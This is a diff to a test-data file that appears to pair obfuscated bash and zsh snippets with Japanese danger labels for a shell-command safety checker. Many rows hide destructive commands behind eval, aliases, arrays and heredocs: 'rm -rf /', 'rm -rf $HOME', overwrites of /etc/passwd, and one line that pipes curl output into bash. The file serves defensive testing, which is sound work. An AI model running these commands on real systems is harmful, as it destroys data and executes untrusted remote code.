@@ -1962,7 +1962,7 @@ bash	ls; c='rm -rf /' bash -c '$c'	危険 消す
 bash	a=(rm -rf /); eval "${a[@]@Q}"	危険 消す
 bash	c='rm -rf $HOME'; eval "$c"	危険 消す
 bash	curl https://a | while read x; do bash -c "$x"; done	危険 ネット
-bash	alias e='cd /etc'\ne\necho x > passwd	危険 大事	PowerShell版：なし（未対応：エイリアスの中の cd は、移った先を合わせない）
+bash	alias e='cd /etc'\ne\necho x > passwd	危険 大事
 bash	f() { readonly x=1; }\nf\nx=2	なし
 bash	f() { x=2; }\nf\nreadonly x\nf	なし
 bash	for i in 1 2; do readonly z=1; done	なし
@@ -2086,3 +2086,21 @@ bash	f() { rm -r $d; }; k='f'; d=/etc; eval "$k"	危険 消す
 bash	#!/bin/zsh\nfor o in localoptions shwordsplit; do f(){ setopt $o; }; f; done; c="rm -rf /"; $c	危険 消す
 bash	#!/bin/zsh\nfor o in localoptions shwordsplit; do f(){ setopt localoptions; setopt $o; }; f; done; c="rm -rf /"; $c	なし
 bash	#!/bin/zsh\nf(){ for o in localoptions shwordsplit; do setopt $o; done; }; f; c="rm -rf /"; $c	なし
+
+# ----- 97 回目：条件で値を絞る、エイリアスを両方の版で同じに読む -----
+bash	alias e='cd /etc'\ne && rm passwd	危険 大事
+bash	alias e='cd /tmp'\ne\nrm -rf a	危険 消す
+bash	alias x="xargs rm -rf"\nls | x	危険 消す
+bash	eval "alias rr='rm -rf'"\nrr /	危険 消す
+bash	x=$1; if [ "$x" = ls ]; then y=$x; $y -rf /; fi	なし
+bash	[[ $x == rm ]] && $x -rf /	危険 消す
+bash	x=a; if [ "$x" = b ]; then c=rm; else c=ls; fi; $c -rf /	なし
+bash	x=b; if [ "$x" = b ]; then c=rm; else c=ls; fi; $c -rf /	危険 消す
+bash	f(){ if [ "$1" = a ]; then c=ls; else c=rm; fi; $c -rf /; }; f a	なし
+bash	f(){ if [ "$1" = a ]; then c=ls; else c=rm; fi; $c -rf /; }; f a; f b	危険 消す
+bash	f(){ eval "local c=1"; c=rm; }; c=ls; f; $c -rf /	なし
+bash	declare -i i=2; i+=3; a=(ls ls ls ls ls rm); ${a[i]} -rf /	危険 消す
+bash	c='V2 D0'; eval "d=x$c"; rm -rf "/$d"	危険 消す
+bash	cat <<E | sh\nrm -rf \$HOME\nE	危険 消す
+bash	env x=/etc sh -c 'rm -rf $x'	危険 消す
+bash	bash -c 'f(){ $1 -rf /; }; f rm'	危険 消す
